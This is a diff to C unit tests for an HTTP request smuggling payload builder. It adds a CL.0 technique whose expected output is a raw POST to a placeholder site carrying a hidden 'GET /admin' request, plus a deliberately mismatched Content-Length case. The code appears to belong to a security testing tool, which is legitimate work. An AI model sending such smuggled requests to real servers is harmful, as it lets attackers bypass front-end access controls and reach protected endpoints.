@@ -29,6 +29,8 @@ static void test_parse_technique(void)
     assert(rh_smuggle_parse_technique("TE.TE", &t) == RH_OK && t == RH_SMUGGLE_TE_TE);
     assert(rh_smuggle_parse_technique("0.cl", &t) == RH_OK && t == RH_SMUGGLE_0_CL);
     assert(rh_smuggle_parse_technique("0.CL", &t) == RH_OK && t == RH_SMUGGLE_0_CL);
+    assert(rh_smuggle_parse_technique("cl.0", &t) == RH_OK && t == RH_SMUGGLE_CL_0);
+    assert(rh_smuggle_parse_technique("CL.0", &t) == RH_OK && t == RH_SMUGGLE_CL_0);
     assert(rh_smuggle_parse_technique("CL.TE", &t) == RH_OK && t == RH_SMUGGLE_CL_TE);
     assert(rh_smuggle_parse_technique("bogus", &t) == RH_ERR_PARSE);
     printf("test_parse_technique passed\n");
@@ -201,6 +203,36 @@ static void test_0_cl(void)
     printf("test_0_cl passed\n");
 }
 
+/* --- CL.0: plain POST, one Content-Length, smuggled (a full request) as the body --- */
+static void test_cl_0(void)
+{
+    rh_buf out;
+    rh_err e = rh_smuggle_build(RH_SMUGGLE_CL_0, "vulnerable-website.com", "/",
+                                 "GET /admin HTTP/1.1\r\nHost: x\r\n\r\n", -1, -1,
+                                 RH_TE_OBFS_DUPE, &out);
+    assert(e == RH_OK);
+    const char *expected = "POST / HTTP/1.1\r\n"
+                           "Host: vulnerable-website.com\r\n"
+                           "Content-Length: 32\r\n"
+                           "\r\n"
+                           "GET /admin HTTP/1.1\r\nHost: x\r\n\r\n";
+    check("CL.0 (default, CL matches body)", &out, expected);
+    rh_buf_free(&out);
+
+    /* cl1 override is honored verbatim, never corrected */
+    e = rh_smuggle_build(RH_SMUGGLE_CL_0, "x", "/", "AB", 1, -1, RH_TE_OBFS_DUPE, &out);
+    assert(e == RH_OK);
+    const char *expected_short = "POST / HTTP/1.1\r\n"
+                                 "Host: x\r\n"
+                                 "Content-Length: 1\r\n" /* wrong on purpose - real len is 2 */
+                                 "\r\n"
+                                 "AB";
+    check("CL.0 (cl1=1, body longer on purpose)", &out, expected_short);
+    rh_buf_free(&out);
+
+    printf("test_cl_0 passed\n");
+}
+
 /* --- overrides let the caller build an intentionally "wrong" payload,
  * e.g. for off-by-one boundary testing - the builder must never
  * "correct" what's asked for --- */
@@ -243,6 +275,7 @@ signed main(void)
     test_te_cl_matches_portswigger_example();
     test_cl_cl();
     test_0_cl();
+    test_cl_0();
     test_overrides_never_corrected();
     test_rejects_empty_smuggled();
     printf("all T3.2 smuggling payload builder checks passed\n");
